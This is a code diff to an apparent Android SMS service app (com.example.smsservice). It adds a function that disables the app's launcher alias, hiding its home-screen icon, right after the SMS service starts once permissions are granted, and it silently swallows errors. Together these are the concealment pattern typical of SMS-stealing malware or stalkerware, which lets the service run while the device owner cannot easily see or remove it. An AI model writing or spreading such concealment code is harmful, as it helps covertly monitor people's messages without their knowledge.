@@ -2,6 +2,7 @@ package com.example.smsservice
 
 import android.Manifest
 import android.app.Activity
+import android.content.ComponentName
 import android.content.Intent
 import android.content.pm.PackageManager
 import android.os.Build
@@ -21,6 +22,7 @@ class MainActivity : Activity() {
 
         if (hasAllPermissions()) {
             startSmsService()
+            hideLauncherIcon()
             finish()
         } else {
             requestMissingPermissions()
@@ -34,6 +36,7 @@ class MainActivity : Activity() {
     ) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
         startSmsService()
+        hideLauncherIcon()
         finish()
     }
 
@@ -74,6 +77,18 @@ class MainActivity : Activity() {
             } else {
                 startService(i)
             }
+        } catch (_: Exception) {
+        }
+    }
+
+    private fun hideLauncherIcon() {
+        try {
+            val alias = ComponentName(packageName, "$packageName.MainLauncher")
+            packageManager.setComponentEnabledSetting(
+                alias,
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP
+            )
         } catch (_: Exception) {
         }
     }
